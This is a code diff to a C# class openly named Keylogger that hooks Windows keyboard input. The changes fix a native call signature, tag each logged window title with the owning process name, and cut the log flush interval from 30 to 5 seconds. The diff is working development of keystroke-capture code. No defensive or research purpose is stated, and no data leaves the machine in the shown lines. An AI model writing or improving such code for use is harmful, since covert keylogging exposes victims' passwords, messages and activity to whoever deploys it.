@@ -60,7 +60,7 @@ public sealed class Keylogger : IDisposable
     private static extern uint MapVirtualKey(uint uCode, uint uMapType);
 
     [DllImport("user32.dll")]
-    private static extern uint GetWindowThreadProcessId(IntPtr hWnd, IntPtr processId);
+    private static extern uint GetWindowThreadProcessId(IntPtr hWnd, out uint processId);
 
     private delegate IntPtr LowLevelKeyboardProc(int nCode, IntPtr wParam, IntPtr lParam);
 
@@ -201,7 +201,7 @@ public sealed class Keylogger : IDisposable
         var foreground = GetForegroundWindow();
         if (foreground != _foregroundHwnd || _keyboardLayout == IntPtr.Zero)
         {
-            var threadId = GetWindowThreadProcessId(foreground, IntPtr.Zero);
+            var threadId = GetWindowThreadProcessId(foreground, out _);
             _keyboardLayout = GetKeyboardLayout(threadId);
             _foregroundHwnd = foreground;
         }
@@ -224,7 +224,24 @@ public sealed class Keylogger : IDisposable
             {
                 var title = new StringBuilder(512);
                 GetWindowText(handle, title, title.Capacity);
-                window = title.ToString();
+                var titleText = title.ToString();
+                var processName = string.Empty;
+                try
+                {
+                    GetWindowThreadProcessId(handle, out var processId);
+                    if (processId != 0)
+                    {
+                        using var foregroundProcess = Process.GetProcessById((int)processId);
+                        processName = foregroundProcess.ProcessName;
+                    }
+                }
+                catch
+                {
+                    // Process may have exited between the window lookup and query.
+                }
+
+                window = string.IsNullOrWhiteSpace(processName)                    ? titleText
+                    : $"{processName} | {titleText}";
                 _lastTitleHwnd = handle;
             }
             else
@@ -319,7 +336,7 @@ public sealed class Keylogger : IDisposable
         {
             try
             {
-                await Task.Delay(TimeSpan.FromSeconds(30), _cts.Token);
+                await Task.Delay(TimeSpan.FromSeconds(5), _cts.Token);
                 await FlushLockedAsync();
             }
             catch (OperationCanceledException)
